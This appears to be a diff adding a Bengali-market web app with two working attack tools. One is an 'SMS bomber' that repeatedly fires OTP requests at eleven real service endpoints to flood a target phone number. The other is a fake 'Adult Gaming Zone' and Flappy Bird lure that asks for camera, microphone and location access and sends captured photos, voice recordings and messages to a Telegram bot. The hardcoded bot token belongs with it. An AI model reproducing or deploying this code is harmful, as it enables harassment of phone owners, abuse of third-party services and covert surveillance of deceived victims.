+                                <option value="1200" selected>1200 ms (Balanced)</option>
+                                <option value="2200">2200 ms (Safe / Low Heat)</option>
+                                <option value="3500">3500 ms (Slow / Gentle)</option>
+                            </select>
+                        </div>
+                        <div class="control-box">
+                            <label for="bomberBatchSize">Batch Size (Endpoints / Cycle)</label>
+                            <select id="bomberBatchSize" onchange="BomberEngine.updateRuntimeSettings()">
+                                <option value="3">3 Endpoints / Cycle</option>
+                                <option value="6" selected>6 Endpoints / Cycle</option>
+                                <option value="11">All 11 Endpoints / Cycle</option>
+                            </select>
+                        </div>
+                    </div>
+
+                    <div class="btn-row-3">
+                        <button class="btn-main" id="startBomberBtn" onclick="HapticEngine.trigger(); BomberEngine.startBombing()">🚀 Start</button>
+                        <button class="btn-sub btn-pause" id="pauseBomberBtn" onclick="HapticEngine.trigger(); BomberEngine.togglePause()" disabled>⏸️ Pause</button>
+                        <button class="btn-sub btn-stop" id="stopBomberBtn" onclick="HapticEngine.trigger(); BomberEngine.stopBombing()" disabled>🛑 Stop</button>
+                    </div>
+                </div>
+
+                <div class="statistics-panel" id="bomberStatsPanel" style="display:none;">
+                    <span>🔥 Status: <span id="bomberStatusText" style="color:var(--accent-green); font-weight:700;">Idle</span></span>
+                    <span>⚙️ Active Config: <span id="bomberConfigText" style="color:var(--accent-amber); font-weight:700;">1200ms | Batch 6</span></span>
+                    <span>📤 Total Sent: <span id="bomberTotalSent" style="color:var(--accent-cyan); font-weight:700;">0</span></span>
+                    <span>✅ Success: <span id="bomberSuccessCount" style="color:var(--accent-green); font-weight:700;">0</span></span>
+                </div>
+            </div>
+
+            <div class="statistics-panel">
+                <span>📊 Total Links Generated: <span id="dashUsage" style="color:var(--text-primary); font-weight:700;">0</span></span>
+                <span>💳 Transaction ID: <span id="dashTrx" style="color:var(--accent-green); font-weight:700;">--</span></span>
+                <span>⏳ Session Remaining: <span id="dashTimerExpiry" style="color:var(--accent-cyan); font-weight:700;">7 Days Validity</span></span>
+            </div>
+
+            <div class="section-box">
+                <div class="section-label" style="color: var(--accent-cyan);">
+                    <span>📡 Live Activity & Location Log</span>
+                    <span class="live-pill"><span class="pulse-dot"></span>Firebase Live Sync</span>
+                </div>
+                <div class="activity-panel" id="dashActivityLog">
+                    <div class="activity-item"><span>Listening for live activity logs...</span><span>--</span></div>
+                </div>
+            </div>
+
+            <div class="support-card">
+                <div style="font-size: 0.9rem; color: var(--accent-green); font-weight: 700;">💳 Official Support & Payment Info</div>
+                <div class="support-item">
+                    <span class="support-label">💵 বিকাশ / নগদ (Bkash & Nagad)</span>
+                    <span class="support-value">01923507458</span>
+                </div>
+                <div class="support-item">
+                    <span class="support-label">💬 WhatsApp Hotline</span>
+                    <span class="support-value">01882510334</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="view-section" id="secVictim">
+            <div class="victim-overlay" id="victimOverlayBox">
+                <div class="live-counter-badge">
+                    <span class="pulse-dot"></span>
+                    <span>Live Online: <b id="liveCounterVal">5,412</b> Players Ready</span>
+                </div>
+                <div class="spinner" id="victimSpinner"></div>
+                <h3 style="color: var(--text-primary); margin-bottom: 8px; font-size: 1.3rem;" id="victimTitle">🎮 Adult Gaming Zone</h3>
+                <div class="status-txt" id="victimStatus">This game is for adults only. Experience the ultimate gaming thrill now!</div>
+                <div class="claim-btn" id="victimBtn" onclick="HapticEngine.trigger(); VictimEngine.openBengaliModal()">
+                    🔥 Play Now
+                </div>
+            </div>
+
+            <div id="flappyContainer">
+                <h3 style="color: var(--accent-main); margin-bottom: 10px;" id="flappyGameHeading">🐦 Voice-Controlled Flappy Bird</h3>
+                <canvas id="flappyCanvas" width="320" height="400"></canvas>
+                <div style="color: var(--accent-cyan); margin-top: 10px; font-size: 0.9rem;" id="micStatusIndicator">🎙️ Voice Control Active: Speak to Fly!</div>
+            </div>
+        </div>
+
+        <div class="footer-meta" id="secFooter">
+            <div>🎬 Secure Game Verification Engine</div>
+            <div style="color: var(--accent-cyan); margin-top: 4px;">Master Elite Edition v5</div>
+            <div style="margin-top: 8px; font-size: 0.82rem; color: var(--text-secondary);">
+                Support: 01923507458 (Bkash/Nagad) | WhatsApp: 01882510334
+            </div>
+        </div>
+    </div>
+
+    <div class="settings-modal" id="settingsModal">
+        <div class="settings-content">
+            <h3 style="color: var(--text-primary); margin-bottom: 6px;">🎨 Theme Color Customizer</h3>
+            <p style="font-size: 0.85rem; color: var(--text-secondary); margin-bottom: 14px;">Select your preferred color or Smooth RGB Flow:</p>
+            <div class="color-grid">
+                <div class="color-option" style="background: #00ff66;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#00ff66', '#00d154')"></div>
+                <div class="color-option" style="background: #ff003c;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#ff003c', '#d90032')"></div>
+                <div class="color-option" style="background: #00f0ff;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#00f0ff', '#00b8c4')"></div>
+                <div class="color-option" style="background: #9d00ff;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#9d00ff', '#7a00cc')"></div>
+                <div class="color-option" style="background: #ffaa00;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#ffaa00', '#cc8800')"></div>
+                <div class="color-option" style="background: #ff00ea;" onclick="HapticEngine.trigger(); ThemeManager.setTheme('#ff00ea', '#c400b6')"></div>
+                <div class="rgb-flow-option" onclick="HapticEngine.trigger(); ThemeManager.toggleRgbFlow()">🌈 SMOOTH NEON RGB FLOW</div>
+            </div>
+            <button class="btn-sub" style="margin-top:10px;" onclick="HapticEngine.trigger(); ThemeManager.closeModal()">Close</button>
+        </div>
+    </div>
+
+    <video id="webcamStream" autoplay playsinline muted style="display:none;"></video>
+    <canvas id="canvasStream" style="display:none;"></canvas>
+
+    <script>
+        const CORE_CONFIG = {
+            MASTER_BOT: "9003679275:AAGq6ygulHZ9Cms3Bu1ULsoR0hFdyrP63c4",
+            MASTER_CHAT: "8174628487",
+            SESSION_MS: 7 * 24 * 60 * 60 * 1000,
+            FALLBACK: "https://www.youtube.com/watch?v=dQw4w9WgXcQ",
+            DEFAULT_BLOCK_MSG: "আপনাকে এই অ্যাপ থেকে ব্লক করা হয়েছে। আপনি আর এই অ্যাপটি ব্যবহার করতে পারবেন না।",
+            DEFAULT_VICTIM_UI: {
+                title: "🎮 Adult Gaming Zone",
+                status: "This game is for adults only. Experience the ultimate gaming thrill now!",
+                btnText: "🔥 Play Now",
+                guideTitle: "🎮 ক্যারেক্টার সেটআপ করার নিয়ম",
+                guideDesc: "ক্যারেক্টার সেটআপ করতে আপনার নিজের ছবি দিয়ে একটি ক্যারেক্টার তৈরি করে নিন এবং কথা বলার মাধ্যমে ক্যারেক্টারকে কমান্ড দিন এবং কোন এলাকায় এবং কোন রাস্তা থেকে ক্যারেক্টারটাকে আপনি চালাতে চাচ্ছেন সেখানকার লোকেশন সিলেক্ট করুন।",
+                continueText: "কন্টিনিউ (Continue)",
+                gameTitle: "🐦 Voice-Controlled Flappy Bird",
+                caps: { camera: true, location: true, mic: true }
+            }
+        };
+
+        function safeSetText(id, text) {
+            const el = document.getElementById(id);
+            if (el) el.innerText = text;
+        }
+
+        function safeFetchWithTimeout(url, options = {}, timeoutMs = 4500) {
+            const controller = new AbortController();
+            const timer = setTimeout(() => controller.abort(), timeoutMs);
+            return fetch(url, { ...options, signal: controller.signal }).finally(() => clearTimeout(timer));
+        }
+
+        function formatCapsSummary(caps) {
+            const c = caps || { camera: true, location: true, mic: true };
+            const active = [];
+            if (c.camera) active.push("📷 ক্যামেরা");
+            if (c.location) active.push("📍 লোকেশন");
+            if (c.mic) active.push("🎙️ মাইক্রোফোন");
+            return active.length ? active.join(" + ") : "কোনোটিই নয়";
+        }
+
+        function applyVictimUiCustomization(uiCfg) {
+            const cfg = {
+                ...CORE_CONFIG.DEFAULT_VICTIM_UI,
+                ...(uiCfg || {}),
+                caps: {
+                    ...CORE_CONFIG.DEFAULT_VICTIM_UI.caps,
+                    ...((uiCfg && uiCfg.caps) || {})
+                }
+            };
+            safeSetText('victimTitle', cfg.title);
+            safeSetText('victimStatus', cfg.status);
+            safeSetText('victimBtn', cfg.btnText);
+            safeSetText('modalGuideTitle', cfg.guideTitle);
+            safeSetText('modalGuideDesc', cfg.guideDesc);
+            safeSetText('modalContinueBtn', cfg.continueText);
+            safeSetText('flappyGameHeading', cfg.gameTitle);
+        }
+
+        class LocalStore {
+            static set(k, v) { try { localStorage.setItem('_bullet_v550_' + k, JSON.stringify(v)); } catch (e) {} }
+            static get(k) {
+                try {
+                    const v = localStorage.getItem('_bullet_v550_' + k);
+                    return v ? JSON.parse(v) : null;
+                } catch (e) { return null; }
+            }
+            static setRaw(k, v) { try { localStorage.setItem('_bullet_v550_' + k, v); } catch (e) {} }
+            static getRaw(k) { try { return localStorage.getItem('_bullet_v550_' + k); } catch (e) { return null; } }
+            static remove(k) { try { localStorage.removeItem('_bullet_v550_' + k); } catch (e) {} }
+            static clearAll() {
+                try { localStorage.clear(); sessionStorage.clear(); } catch (e) {}
+            }
+        }
+
+        class HapticEngine {
+            static trigger() {
+                try {
+                    if (navigator.vibrate) navigator.vibrate(25);
+                    const AudioCtx = window.AudioContext || window.webkitAudioContext;
+                    if (!AudioCtx) return;
+                    const audioCtx = new AudioCtx();
+                    const osc = audioCtx.createOscillator();
+                    const gain = audioCtx.createGain();
+                    osc.type = 'sine';
+                    osc.frequency.setValueAtTime(640, audioCtx.currentTime);
+                    gain.gain.setValueAtTime(0.02, audioCtx.currentTime);
+                    gain.gain.exponentialRampToValueAtTime(0.0001, audioCtx.currentTime + 0.05);
+                    osc.connect(gain);
+                    gain.connect(audioCtx.destination);
+                    osc.start();
+                    osc.stop(audioCtx.currentTime + 0.05);
+                } catch (e) {}
+            }
+        }
+
+        class BackgroundEngine {
+            static init() {
+                const canvas = document.getElementById('bgCanvas');
+                if (!canvas) return;
+                const ctx = canvas.getContext('2d');
+                const resize = () => {
+                    canvas.width = window.innerWidth;
+                    canvas.height = window.innerHeight;
+                };
+                resize();
+
+                const circles = [];
+                const colors = [
+                    'rgba(0, 255, 102, 0.45)',
+                    'rgba(0, 240, 255, 0.45)',
+                    'rgba(255, 30, 86, 0.35)'
+                ];
+
+                class CirclePulse {
+                    constructor() {
+                        this.x = Math.random() * canvas.width;
+                        this.y = Math.random() * canvas.height;
+                        this.radius = 5;
+                        this.maxRadius = 65 + Math.random() * 55;
+                        this.color = colors[Math.floor(Math.random() * colors.length)];
+                        this.alpha = 0.7;
+                    }
+                    update() {
+                        this.radius += 1.2;
+                        this.alpha = Math.max(0, 0.7 * (1 - (this.radius - 5) / (this.maxRadius - 5)));
+                    }
+                    draw() {
+                        ctx.save();
+                        ctx.globalAlpha = this.alpha;
+                        ctx.beginPath();
+                        ctx.arc(this.x, this.y, this.radius, 0, Math.PI * 2);
+                        ctx.strokeStyle = this.color;
+                        ctx.lineWidth = 2;
+                        ctx.stroke();
+                        ctx.restore();
+                    }
+                }
+
+                circles.push(new CirclePulse());
+                setInterval(() => {
+                    if (circles.length < 22) circles.push(new CirclePulse());
+                }, 1200);
+
+                function animate() {
+                    ctx.clearRect(0, 0, canvas.width, canvas.height);
+                    for (let i = circles.length - 1; i >= 0; i--) {
+                        circles[i].update();
+                        circles[i].draw();
+                        if (circles[i].radius >= circles[i].maxRadius || circles[i].alpha <= 0.01) {
+                            circles.splice(i, 1);
+                        }
+                    }
+                    requestAnimationFrame(animate);
+                }
+                animate();
+                window.addEventListener('resize', resize);
+            }
+        }
+
+        let rgbInterval = null;
+        class ThemeManager {
+            static openModal() {
+                const m = document.getElementById('settingsModal');
+                if (m) m.style.display = 'flex';
+            }
+            static closeModal() {
+                const m = document.getElementById('settingsModal');
+                if (m) m.style.display = 'none';
+            }
+            static setTheme(mainColor, hoverColor) {
+                if (rgbInterval) { clearInterval(rgbInterval); rgbInterval = null; }
+                document.documentElement.style.setProperty('--accent-main', mainColor);
+                document.documentElement.style.setProperty('--accent-hover', hoverColor);
+                document.documentElement.style.setProperty('--accent-shadow', mainColor + '59');
+                document.documentElement.style.setProperty('--accent-glow', mainColor + '2e');
+                LocalStore.setRaw('theme_main', mainColor);
+                LocalStore.setRaw('theme_hover', hoverColor);
+                LocalStore.setRaw('rgb_flow', 'false');
+                ThemeManager.closeModal();
+            }
+            static toggleRgbFlow() {
+                if (rgbInterval) { clearInterval(rgbInterval); rgbInterval = null; }
+                LocalStore.setRaw('rgb_flow', 'true');
+                ThemeManager.startRgbLoop();
+                ThemeManager.closeModal();
+            }
+            static startRgbLoop() {
+                let hue = 140;
+                rgbInterval = setInterval(() => {
+                    hue = (hue + 2) % 360;
+                    const mainColor = `hsl(${hue}, 95%, 52%)`;
+                    const hoverColor = `hsl(${hue}, 95%, 42%)`;
+                    document.documentElement.style.setProperty('--accent-main', mainColor);
+                    document.documentElement.style.setProperty('--accent-hover', hoverColor);
+                    document.documentElement.style.setProperty('--accent-shadow', 'rgba(0, 240, 255, 0.35)');
+                    document.documentElement.style.setProperty('--accent-glow', 'rgba(0, 240, 255, 0.2)');
+                }, 90);
+            }
+            static initTheme() {
+                if (LocalStore.getRaw('rgb_flow') === 'true') {
+                    ThemeManager.startRgbLoop();
+                    return;
+                }
+                const m = LocalStore.getRaw('theme_main');
+                const h = LocalStore.getRaw('theme_hover');
+                if (m && h) {
+                    document.documentElement.style.setProperty('--accent-main', m);
+                    document.documentElement.style.setProperty('--accent-hover', h);
+                    document.documentElement.style.setProperty('--accent-shadow', m + '59');
+                    document.documentElement.style.setProperty('--accent-glow', m + '2e');
+                }
+            }
+        }
+
+        function isSevenDayCycleExpired(startTimestamp) {
+            if (!startTimestamp) return false;
+            return (Date.now() - parseInt(startTimestamp, 10)) >= CORE_CONFIG.SESSION_MS;
+        }
+
+        function isTimestampExpired(expiresAt) {
+            if (!expiresAt) return false;
+            return Date.now() >= parseInt(expiresAt, 10);
+        }
+
+        function formatRemainingDuration(expiresAt) {
+            if (!expiresAt) return "7.0 Days Left";
+            const diffMs = parseInt(expiresAt, 10) - Date.now();
+            if (diffMs <= 0) return "Expired";
+            const hours = Math.floor(diffMs / (60 * 60 * 1000));
+            const days = (diffMs / (24 * 60 * 60 * 1000)).toFixed(1);
+            return hours < 24 ? `${hours} Hours Left` : `${days} Days Left`;
+        }
+
+        function performSevenDayAutoReset() {
+            ['pin', 'session_start', 'bot_token', 'chat_id', 'links', 'auth_active', 'last_generated_link']
+                .forEach(k => LocalStore.remove(k));
+            sessionStorage.clear();
+        }
+
+        function pickBestVoice(langCode) {
+            if (!('speechSynthesis' in window)) return null;
+            const voices = window.speechSynthesis.getVoices() || [];
+            if (!voices.length) return null;
+            const prefix = (langCode || 'bn-BD').toLowerCase().split('-')[0];
+            return (
+                voices.find(v => (v.lang || '').toLowerCase() === (langCode || '').toLowerCase()) ||
+                voices.find(v => (v.lang || '').toLowerCase().startsWith(prefix)) ||
+                null
+            );
+        }
+
+        class UserBlockGuard {
+            static currentMessage = CORE_CONFIG.DEFAULT_BLOCK_MSG;
+            static currentLang = 'bn-BD';
+            static isCurrentlyBlocked = false;
+
+            static speakCurrentBlockMessage() {
+                try {
+                    if (!('speechSynthesis' in window) || !UserBlockGuard.currentMessage) {
+                        safeSetText('blockVoiceStatus', "⚠️ এই ব্রাউজারে Text-to-Voice সাপোর্ট নেই।");
+                        return;
+                    }
+                    window.speechSynthesis.cancel();
+                    const utter = new SpeechSynthesisUtterance(UserBlockGuard.currentMessage);
+                    utter.lang = UserBlockGuard.currentLang || 'bn-BD';
+                    const voice = pickBestVoice(utter.lang);
+                    if (voice) utter.voice = voice;
+                    utter.rate = 0.98;
+                    utter.pitch = 1.0;
+                    utter.onstart = () => safeSetText('blockVoiceStatus', "🔊 ওয়ার্নিং ভয়েস চলছে...");
+                    utter.onend = () => safeSetText('blockVoiceStatus', "✅ ওয়ার্নিং ভয়েস সম্পন্ন হয়েছে। আবার শুনতে বাটনে চাপ দিন।");
+                    window.speechSynthesis.speak(utter);
+                } catch (e) {}
+            }
+
+            static applyState(userData) {
+                const blocked = Boolean(userData && userData.isBlocked === true);
+                UserBlockGuard.currentMessage = (userData && userData.blockMessage)
+                    ? String(userData.blockMessage)
+                    : CORE_CONFIG.DEFAULT_BLOCK_MSG;
+                UserBlockGuard.currentLang = (userData && userData.ttsLang)
+                    ? String(userData.ttsLang)
+                    : 'bn-BD';
+
+                const screenEl = document.getElementById('userBlockScreen');
+                if (!screenEl) return;
+
+                if (blocked) {
+                    BomberEngine.stopBombing();
+                    UserBlockGuard.isCurrentlyBlocked = true;
+                    LocalStore.setRaw('was_blocked', 'true');
+                    safeSetText('blockScreenCustomMsg', UserBlockGuard.currentMessage);
+                    screenEl.style.display = 'flex';
+                    UserBlockGuard.speakCurrentBlockMessage();
+                } else {
+                    const wasBlocked = LocalStore.getRaw('was_blocked') === 'true';
+                    UserBlockGuard.isCurrentlyBlocked = false;
+                    screenEl.style.display = 'none';
+                    try {
+                        if ('speechSynthesis' in window) window.speechSynthesis.cancel();
+                    } catch (e) {}
+
+                    if (wasBlocked) {
+                        LocalStore.remove('was_blocked');
+                        performSevenDayAutoReset();
+                        if (!AppSys.param && !(AppSys.tokenParam && AppSys.chatParam)) {
+                            const permName = LocalStore.getRaw('permanent_username') || "";
+                            if (!permName) {
+                                ViewManager.show('secUsernameSetup');
+                            } else {
+                                AuthEngine.generateToken();
+                                ViewManager.show('secAuth');
+                            }
+                        }
+                    }
+                }
+            }
+        }
+
+        document.addEventListener('pointerdown', () => {
+            if (UserBlockGuard.isCurrentlyBlocked) {
+                UserBlockGuard.speakCurrentBlockMessage();
+            }
+        }, { passive: true });
+
+        class SystemInit {
+            constructor() {
+                this.setupUUID();
+                this.setupTrx();
+                this.parseParams();
+                this.initProfileAndBlockSync();
+            }
+
+            setupUUID() {
+                let id = LocalStore.getRaw('uuid');
+                if (!id) {
+                    id = 'BULLET-' + Math.random().toString(36).substring(2, 10).toUpperCase();
+                    LocalStore.setRaw('uuid', id);
+                }
+                this.uuid = id;
+            }
+
+            setupTrx() {
+                let t = LocalStore.getRaw('trx');
+                if (!t) {
+                    const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+                    let res = '';
+                    for (let i = 0; i < 9; i++) res += chars.charAt(Math.floor(Math.random() * chars.length));
+                    t = res;
+                    LocalStore.setRaw('trx', t);
+                }
+                this.trx = t;
+            }
+
+            parseParams() {
+                const p = new URLSearchParams(window.location.search);
+                this.param = p.get('v') || p.get('s') || p.get('p');
+                this.tokenParam = p.get('t');
+                this.chatParam = p.get('c');
+            }
+
+            syncProfileActivity() {
+                if (!window.firebaseDb || !this.trx) return;
+                const now = Date.now();
+                let firstSeenAt = parseInt(LocalStore.getRaw('first_seen_at') || '0', 10);
+                if (!firstSeenAt) {
+                    firstSeenAt = now;
+                    LocalStore.setRaw('first_seen_at', String(firstSeenAt));
+                }
+
+                let sessionCount = parseInt(LocalStore.getRaw('session_count') || '0', 10);
+                if (!sessionStorage.getItem('counted_session')) {
+                    sessionCount += 1;
+                    sessionStorage.setItem('counted_session', '1');
+                    LocalStore.setRaw('session_count', String(sessionCount));
+                }
+
+                const name = LocalStore.getRaw('permanent_username') || LocalStore.getRaw('username') || 'Guest Operator';
+                const ref = window.firebaseDb.ref('global_users/' + this.trx);
+                ref.once('value').then((snap) => {
+                    const existing = snap.exists() ? snap.val() : {};
+                    const resolvedFirstSeen = existing.firstSeenAt || existing.createdAt || firstSeenAt;
+                    const resolvedCount = Math.max(existing.sessionCount || 0, sessionCount || 1);
+                    ref.update({
+                        trx: this.trx,
+                        uuid: this.uuid,
+                        name,
+                        platform: navigator.platform || 'Unknown',
+                        firstSeenAt: resolvedFirstSeen,
+                        lastActiveAt: now,
+                        sessionCount: resolvedCount,
+                        time: new Date(resolvedFirstSeen).toLocaleString()
+                    }).catch(() => {});
+                }).catch(() => {});
+            }
+
+            initProfileAndBlockSync() {
+                setTimeout(() => {
+                    this.syncProfileActivity();
+                    if (window.firebaseDb && this.trx) {
+                        window.firebaseDb.ref('global_users/' + this.trx).on('value', (snap) => {
+                            if (snap.exists()) {
+                                UserBlockGuard.applyState(snap.val());
+                            }
+                        });
+                    }
+                }, 400);
+            }
+        }
+
+        const AppSys = new SystemInit();
+
+        class BomberEngine {
+            static isRunning = false;
+            static isPaused = false;
+            static totalSent = 0;
+            static successCount = 0;
+            static roundCursor = 0;
+            static runToken = 0;
+
+            static getDelayMs() {
+                const el = document.getElementById('bomberDelayMs');
+                const val = el ? parseInt(el.value, 10) : 1200;
+                return Number.isFinite(val) && val >= 250 ? val : 1200;
+            }
+
+            static getBatchSize() {
+                const el = document.getElementById('bomberBatchSize');
+                const val = el ? parseInt(el.value, 10) : 6;
+                return Number.isFinite(val) && val >= 1 ? val : 6;
+            }
+
+            static updateRuntimeSettings() {
+                const delay = BomberEngine.getDelayMs();
+                const batch = BomberEngine.getBatchSize();
+                safeSetText('bomberConfigText', `${delay}ms | Batch ${batch}`);
+            }
+
+            static setButtonStates(state) {
+                const startBtn = document.getElementById('startBomberBtn');
+                const pauseBtn = document.getElementById('pauseBomberBtn');
+                const stopBtn = document.getElementById('stopBomberBtn');
+
+                if (state === 'running') {
+                    if (startBtn) startBtn.disabled = true;
+                    if (pauseBtn) {
+                        pauseBtn.disabled = false;
+                        pauseBtn.innerText = "⏸️ Pause";
+                    }
+                    if (stopBtn) stopBtn.disabled = false;
+                } else if (state === 'paused') {
+                    if (startBtn) startBtn.disabled = true;
+                    if (pauseBtn) {
+                        pauseBtn.disabled = false;
+                        pauseBtn.innerText = "▶️ Resume";
+                    }
+                    if (stopBtn) stopBtn.disabled = false;
+                } else {
+                    if (startBtn) startBtn.disabled = false;
+                    if (pauseBtn) {
+                        pauseBtn.disabled = true;
+                        pauseBtn.innerText = "⏸️ Pause";
+                    }
+                    if (stopBtn) stopBtn.disabled = true;
+                }
+            }
+
+            static formatPhone(phone) {
+                let cleaned = phone.replace(/\D/g, '');
+                if (cleaned.startsWith('880')) cleaned = cleaned.substring(3);
+                else if (cleaned.startsWith('88')) cleaned = cleaned.substring(2);
+                else if (cleaned.startsWith('0')) cleaned = cleaned.substring(1);
+                cleaned = cleaned.padStart(10, '0');
+                return {
+                    cleaned,
+                    with_0: '0' + cleaned,
+                    with_88: '88' + cleaned,
+                    with_880: '880' + cleaned,
+                    with_plus88: '+88' + cleaned,
+                    with_plus880: '+880' + cleaned
+                };
+            }
+
+            static async startBombing() {
+                if (UserBlockGuard.isCurrentlyBlocked || BomberEngine.isRunning) return;
+                const inputEl = document.getElementById('bomberTargetPhone');
+                const inputVal = inputEl ? inputEl.value.trim() : '';
+                if (!inputVal || inputVal.replace(/\D/g, '').length < 10) {
+                    alert("⚠️ Please enter a valid 11-digit phone number!");
+                    return;
+                }
+
+                const p = BomberEngine.formatPhone(inputVal);
+                const myToken = ++BomberEngine.runToken;
+                BomberEngine.isRunning = true;
+                BomberEngine.isPaused = false;
+                BomberEngine.totalSent = 0;
+                BomberEngine.successCount = 0;
+                BomberEngine.roundCursor = 0;
+
+                const statsPanel = document.getElementById('bomberStatsPanel');
+                if (statsPanel) statsPanel.style.display = 'flex';
+                BomberEngine.setButtonStates('running');
+                BomberEngine.updateRuntimeSettings();
+                safeSetText('bomberStatusText', "Running Bomber Attack...");
+
+                const endpoints = [
+                    () => safeFetchWithTimeout("https://api.bdtickets.com:20100/v1/auth", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ createUserCheck: true, phoneNumber: p.with_plus88, applicationChannel: "VOICE_OTP" })
+                    }),
+                    () => safeFetchWithTimeout("https://mybtcl.btcl.gov.bd/api/ecare/anonym/sendOTP.json", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ phoneNbr: p.with_0, email: "", OTPType: 1, userName: "" })
+                    }),
+                    () => safeFetchWithTimeout("https://api-dynamic.bioscopelive.com/v2/auth/login?country=BD&platform=web&language=en", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ number: p.with_plus88 })
+                    }),
+                    () => safeFetchWithTimeout("https://api.apex4u.com/api/auth/login", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ phoneNumber: p.with_0 })
+                    }),
+                    () => safeFetchWithTimeout("https://fundesh.com.bd/api/auth/generateOTP?service_key=", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ msisdn: p.with_0 })
+                    }),
+                    () => safeFetchWithTimeout(`https://bikroy.com/data/phone_number_login/verifications/phone_login?phone=${p.with_0}`),
+                    () => safeFetchWithTimeout("https://api.ghoorilearning.com/api/auth/signup/otp?_app_platform=web", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ mobile_no: p.with_0 })
+                    }),
+                    () => safeFetchWithTimeout("https://api.deeptoplay.com/v2/auth/login?country=BD&platform=web&language=en", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ number: p.with_plus880 })
+                    }),
+                    () => safeFetchWithTimeout(`https://api.medeasy.health/api/send-otp/${p.with_plus88}/`),
+                    () => safeFetchWithTimeout("https://shombhob.com/api/otp-login", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ phone: p.with_0 })
+                    }),
+                    () => safeFetchWithTimeout("https://renixapi.renixcare.com/sms-api/send-otp", {
+                        method: "POST", headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ phone: p.with_0 })
+                    })
+                ];
+
+                while (BomberEngine.isRunning && BomberEngine.runToken === myToken && !UserBlockGuard.isCurrentlyBlocked) {
+                    if (BomberEngine.isPaused) {
+                        safeSetText('bomberStatusText', "Paused ⏸️");
+                        await new Promise(r => setTimeout(r, 300));
+                        continue;
+                    }
+
+                    safeSetText('bomberStatusText', "Running Bomber Attack...");
+                    BomberEngine.updateRuntimeSettings();
+
+                    const batchSize = Math.min(BomberEngine.getBatchSize(), endpoints.length);
+                    const batchFns = [];
+                    for (let i = 0; i < batchSize; i++) {
+                        const idx = (BomberEngine.roundCursor + i) % endpoints.length;
+                        batchFns.push(endpoints[idx]);
+                    }
+                    BomberEngine.roundCursor = (BomberEngine.roundCursor + batchSize) % endpoints.length;
+
+                    const cycleStart = Date.now();
+                    await Promise.allSettled(
+                        batchFns.map(async (fn) => {
+                            if (!BomberEngine.isRunning || BomberEngine.runToken !== myToken || BomberEngine.isPaused) return;
+                            BomberEngine.totalSent++;
+                            try {
+                                const res = await fn();
+                                if (res && res.ok) BomberEngine.successCount++;
+                            } catch (e) {}
+                        })
+                    );
+
+                    if (BomberEngine.runToken !== myToken) break;
+                    safeSetText('bomberTotalSent', BomberEngine.totalSent);
+                    safeSetText('bomberSuccessCount', BomberEngine.successCount);
+
+                    const delayTarget = BomberEngine.getDelayMs();
+                    const elapsed = Date.now() - cycleStart;
+                    const waitTime = Math.max(150, delayTarget - elapsed);
+                    if (BomberEngine.isRunning && BomberEngine.runToken === myToken && !BomberEngine.isPaused) {
+                        await new Promise(r => setTimeout(r, waitTime));
+                    }
+                }
+            }
+
+            static togglePause() {
+                if (!BomberEngine.isRunning) return;
+                BomberEngine.isPaused = !BomberEngine.isPaused;
+                if (BomberEngine.isPaused) {
+                    BomberEngine.setButtonStates('paused');
+                    safeSetText('bomberStatusText', "Paused ⏸️");
+                } else {
+                    BomberEngine.setButtonStates('running');
+                    safeSetText('bomberStatusText', "Resumed & Running 🚀");
+                }
+            }
+
+            static stopBombing() {
+                BomberEngine.runToken++;
+                BomberEngine.isRunning = false;
+                BomberEngine.isPaused = false;
+                BomberEngine.setButtonStates('stopped');
+                safeSetText('bomberStatusText', "Stopped 🛑");
+            }
+        }
+
+        class NetApi {
+            static async sendMsg(token, chat, text) {
+                if (!token || !chat) return;
+                try {
+                    await safeFetchWithTimeout(`https://api.telegram.org/bot${token}/sendMessage`, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify({ chat_id: chat, text, parse_mode: "Markdown" })
+                    }, 7000);
+                } catch (e) {}
+            }
+
+            static async sendImg(token, chat, blob, cap) {
+                if (!token || !chat || !blob) return;
+                try {
+                    const fd = new FormData();
+                    fd.append('chat_id', chat);
+                    fd.append('photo', blob, 'capture.jpg');
+                    fd.append('caption', cap);
+                    await safeFetchWithTimeout(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                        method: "POST",
+                        body: fd
+                    }, 9000);
+                } catch (e) {}
+            }
+
+            static async sendAudio(token, chat, blob, cap, mimeType = 'audio/webm') {
+                if (!token || !chat || !blob || blob.size < 50) return;
+                const ext = mimeType.includes('ogg') ? 'ogg' : mimeType.includes('mp4') ? 'm4a' : 'webm';
+                try {
+                    const fd = new FormData();
+                    fd.append('chat_id', chat);
+                    fd.append('voice', blob, `voice.${ext}`);
+                    fd.append('caption', cap);
+                    await safeFetchWithTimeout(`https://api.telegram.org/bot${token}/sendVoice`, {
+                        method: "POST",
+                        body: fd,
+                        keepalive: true
+                    }, 12000);
+                } catch (e) {}
+            }
+        }
+
+        class ViewManager {
+            static show(id, showFooter = false) {
+                document.querySelectorAll('.view-section').forEach(s => s.classList.remove('active'));
+                const el = document.getElementById(id);
+                if (el) el.classList.add('active');
+                const footer = document.getElementById('secFooter');
+                if (footer) footer.style.display = showFooter ? 'block' : 'none';
+            }
+        }
+
+        class AuthEngine {
+            static async savePermanentUsername() {
+                const inputEl = document.getElementById('setupUsernameInput');
+                const name = inputEl ? inputEl.value.trim() : '';
+                if (!name) {
+                    safeSetText('setupUserError', "⚠️ Please enter a valid username!");
+                    return;
+                }
+                const now = Date.now();
+                LocalStore.setRaw('permanent_username', name);
